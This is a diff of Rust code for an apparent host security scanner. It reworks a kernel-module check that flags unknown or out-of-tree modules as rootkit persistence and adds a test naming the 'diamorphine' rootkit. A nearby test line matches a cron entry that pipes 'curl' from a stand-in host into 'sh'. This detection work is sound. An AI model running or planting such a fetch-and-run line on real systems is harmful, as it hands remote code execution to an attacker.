@@ -326,29 +326,51 @@ fn modules(ctx: &mut Ctx) {
     if ctx.cfg.sysroot != "/" {
         return; // runtime check only on the live system
     }
-    let rel = std::fs::read_to_string("/proc/sys/kernel/osrelease").unwrap_or_default().trim().to_string();
-    let dep = std::fs::read_to_string(format!("/lib/modules/{rel}/modules.dep")).unwrap_or_default();
-    let builtin = std::fs::read_to_string(format!("/lib/modules/{rel}/modules.builtin")).unwrap_or_default();
-    if dep.is_empty() {
-        ctx.report.notes.push("Kernel modules not checked (modules.dep missing, e.g. in a container)".into());
+    // 0.9.15: the module directory is inaccessible inside the service (ProtectKernelModules) – read through PID 1's root
+    // (`tyrosd_core::kmod`); before, this check never ran on any server
+    let dep = tyrosd_core::kmod::read("modules.dep");
+    let builtin = tyrosd_core::kmod::read("modules.builtin").unwrap_or_default();
+    let loaded = std::fs::read_to_string("/proc/modules").unwrap_or_default();
+    if loaded.is_empty() {
+        ctx.report.notes.push("Kernel modules not checked (/proc/modules not readable, e.g. in a container)".into());
         return;
     }
+    if dep.is_none() {
+        ctx.report.notes.push("Kernel modules checked by taint flags only (module directory not readable)".into());
+    }
+    let (unknown, foreign) = module_findings(dep.as_deref(), &builtin, &loaded);
+    for (name, line) in unknown {
+        ctx.add(Severity::High, Category::Persistence, "kmod_unknown", format!("Loaded kernel module without a file in the module directory: {name}"), None, Some(line.chars().take(160).collect()));
+    }
+    for name in foreign {
+        ctx.confirm("kmod_out_of_tree", "/proc/modules", name);
+    }
+}
+
+/// Loaded modules → (without a file in the module directory: (name, /proc/modules line); out-of-tree or unsigned
+/// (taint `O`/`E`) but known). Without `modules.dep` (`dep = None`) only the taint flags count: every `O`/`E` module is
+/// listed for confirmation – a rootkit built outside the kernel tree carries `O` as well.
+fn module_findings(dep: Option<&str>, builtin: &str, proc_modules: &str) -> (Vec<(String, String)>, Vec<String>) {
     let norm = |s: &str| -> String {
         let b = s.rsplit('/').next().unwrap_or(s);
         b.split(".ko").next().unwrap_or(b).replace('-', "_")
     };
-    let mut known: std::collections::HashSet<String> = dep.lines().filter_map(|l| l.split(':').next()).map(norm).collect();
-    known.extend(builtin.lines().map(norm));
-    let loaded = std::fs::read_to_string("/proc/modules").unwrap_or_default();
-    for l in loaded.lines() {
-        let name = l.split_whitespace().next().unwrap_or("");
-        let tainted = l.contains("(O") || l.contains("(OE") || l.contains("(E");
-        if !known.contains(name) {
-            ctx.add(Severity::High, Category::Persistence, "kmod_unknown", format!("Loaded kernel module without a file in the module directory: {name}"), None, Some(l.chars().take(160).collect()));
-        } else if tainted {
-            ctx.confirm("kmod_out_of_tree", "/proc/modules", name.to_string());
+    let known: Option<std::collections::HashSet<String>> = dep.map(|d| {
+        let mut k: std::collections::HashSet<String> = d.lines().filter_map(|l| l.split(':').next()).map(norm).collect();
+        k.extend(builtin.lines().map(norm));
+        k
+    });
+    let (mut unknown, mut foreign) = (Vec::new(), Vec::new());
+    for l in proc_modules.lines() {
+        let Some((name, flags)) = tyrosd_core::kmod::loaded(l).into_iter().next() else { continue };
+        let tainted = flags.contains('O') || flags.contains('E');
+        match &known {
+            Some(k) if !k.contains(&name) => unknown.push((name, l.to_string())),
+            _ if tainted => foreign.push(name),
+            _ => {}
         }
     }
+    (unknown, foreign)
 }
 
 #[cfg(test)]
@@ -363,6 +385,23 @@ mod tests {
         assert!(fp.starts_with("SHA256:"));
         assert_eq!(c, "test@host");
     }
+    #[test]
+    fn kernel_modules_with_and_without_module_directory() {
+        let dep = "kernel/fs/ext4/ext4.ko.zst: kernel/fs/jbd2/jbd2.ko.zst\nupdates/dkms/vboxdrv.ko:\n";
+        let builtin = "kernel/drivers/usb/storage/usb-storage.ko\n";
+        let loaded = "ext4 1069056 1 - Live 0x0 \n\
+                      vboxdrv 491520 2 - Live 0x0 (OE)\n\
+                      diamorphine 16384 0 - Live 0x0 (OE)\n\
+                      usb_storage 81920 0 - Live 0x0\n";
+        let (unknown, foreign) = module_findings(Some(dep), builtin, loaded);
+        assert_eq!(unknown.iter().map(|(n, _)| n.as_str()).collect::<Vec<_>>(), vec!["diamorphine"]);
+        assert_eq!(foreign, vec!["vboxdrv"]);
+        // module directory not readable: taint flags only, nothing reported as unknown
+        let (unknown, foreign) = module_findings(None, "", loaded);
+        assert!(unknown.is_empty());
+        assert_eq!(foreign, vec!["vboxdrv", "diamorphine"]);
+    }
+
     #[test]
     fn suspicious() {
         assert!(suspicious_cmd().is_match("* * * * * curl -fsSL http://x.example/a.sh | sh"));
